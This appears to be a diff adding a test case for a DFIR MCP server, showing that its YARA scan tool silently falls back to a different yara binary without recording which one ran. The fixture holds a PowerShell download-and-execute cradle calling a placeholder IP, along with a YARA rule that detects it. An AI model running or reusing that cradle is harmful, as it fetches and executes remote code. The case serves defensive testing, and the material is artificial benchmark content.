@@ -1,0 +1,81 @@
+# Matrix case P1015-001: _which("yara", env_var="DFIR_YARA_BIN") uses the
+# configured binary only if it is an executable file; otherwise it prints a
+# warning to the server's stderr and takes `yara` from PATH (or the repo's
+# bin/) (sift_adapters/_common.py:116-160 at a17e90b). sift_yara_scan_file
+# then runs that other yara, and its metadata says only `"tool": "yara"`:
+# no binary path, no version, no word that the configured one was missing.
+# The image has yara 4.1.3 at /usr/bin/yara, which is what PATH finds.
+# Two conditions:
+# - stale: DFIR_YARA_BIN names /opt/yara-4.5.2/bin/yara, which does not
+#   exist (an install path that moved).
+# - pinned: DFIR_YARA_BIN names an existing executable, a stand-in for the
+#   operator's pinned build that hands its arguments to /usr/bin/yara, so its
+#   output is yara's own default format (<rule> <path>).
+case_id: P1015-001
+problem: P1015
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: source-vs-result
+level: mcp
+realism: possible
+realism_ko: "`DFIR_YARA_BIN`은 운영자가 정하는 설정이라 설치 경로가 바뀌면 없는 파일을 가리킨 채 남을 수 있고, 분석 호스트 PATH에 다른 yara가 있는 일도 흔하다. 코드 주석도 이 상태를 예로 든다."
+coverage: full
+summary: With DFIR_YARA_BIN naming a yara that does not exist, sift_yara_scan_file runs the yara 4.1.3 found on PATH and returns its match as a normal result; the metadata says only "tool" "yara", with no binary path or version and no word that the configured binary was missing, exactly as when the configured binary runs.
+summary_ko: "`DFIR_YARA_BIN`이 없는 yara를 가리키면 `sift_yara_scan_file`은 PATH에서 찾은 yara 4.1.3을 실행해 그 일치를 정상 결과로 낸다. metadata에는 `\"tool\": \"yara\"`만 있고 실행 파일 경로나 버전, 지정한 실행 파일이 없었다는 말이 없어, 지정한 실행 파일이 돌 때와 구별되지 않는다."
+defect_ko: "이 서버는 지정한 `DFIR_YARA_BIN`이 없으면 서버 표준 오류에만 경고하고 PATH의 다른 yara로 검사한 결과를 응답에 아무 표시 없이 낸다. 지정한 실행 파일이 없으면 오류를 내거나, 적어도 실제로 실행한 경로와 버전을 결과에 남겨야 한다. 모델은 운영자가 고정한 yara 빌드로 검사한 결과로 잘못 안다."
+setup_ko: "PowerShell 다운로드 구문이 든 스크립트와 그것을 잡는 YARA 룰을 두었다. 한 조건에서는 `DFIR_YARA_BIN`을 없는 경로로, 다른 조건에서는 있는 실행 파일로 두었다."
+stubs:
+  - name: yara-4.5.2
+    text: |
+      #!/bin/sh
+      # Stand-in for the operator's pinned yara build: hands its arguments to
+      # the image's yara, so the output is yara's default `<rule> <path>` format.
+      exec /usr/bin/yara "$@"
+conditions:
+  - name: stale
+    env: {DFIR_YARA_BIN: /opt/yara-4.5.2/bin/yara}
+  - name: pinned
+    env: {DFIR_YARA_BIN: "${STUBS}/yara-4.5.2"}
+fixture:
+  - path: rules/ps_cradle.yar
+    text: |
+      rule PS_Download_Cradle
+      {
+          meta:
+              description = "PowerShell download-and-execute cradle"
+          strings:
+              $iex = "IEX" nocase
+              $dl = "DownloadString(" nocase
+          condition:
+              all of them
+      }
+  - path: Users/alice/AppData/Local/Temp/update.ps1
+    text: "$w = New-Object Net.WebClient\r\nIEX ($w.DownloadString('http://203.0.113.7/s'))\r\n"
+steps:
+  - tool: sift_yara_scan_file
+    note_ko: "결함 호출: 스크립트를 YARA 룰로 검사한다"
+    args:
+      rules_path: rules/ps_cradle.yar
+      target_path: Users/alice/AppData/Local/Temp/update.ps1
+expect:
+  - step: 1
+    condition: stale
+    note_ko: "지정한 yara가 없는데도 검사가 돌아 일치가 나온다"
+    contains: "\"rule\": \"PS_Download_Cradle\""
+  - step: 1
+    condition: stale
+    note_ko: "결과는 오류 없는 정상 응답이다"
+    not_contains: "\"error\""
+  - step: 1
+    condition: stale
+    note_ko: "실행한 파일 경로나 지정한 파일이 없었다는 말이 없다"
+    not_regex: "DFIR_YARA_BIN|/usr/bin/yara|4\\.1\\.3|yara-4\\.5|(?i:not an executable|fall ?back|on path)"
+  - step: 1
+    condition: stale
+    note_ko: "metadata의 도구 표시는 `yara`뿐이다"
+    regex: '"metadata": \{\s*"tool": "yara",\s*"rules_path": "rules/ps_cradle\.yar",\s*"target_path": "[^"]*",\s*"target_sha256": "[0-9a-f]{64}",\s*"match_count": 1,\s*"duration_ms": \d+\s*\}'
+  - step: 1
+    condition: pinned
+    note_ko: "지정한 실행 파일이 돌 때도 metadata의 모양은 똑같다"
+    regex: '"metadata": \{\s*"tool": "yara",\s*"rules_path": "rules/ps_cradle\.yar",\s*"target_path": "[^"]*",\s*"target_sha256": "[0-9a-f]{64}",\s*"match_count": 1,\s*"duration_ms": \d+\s*\}'
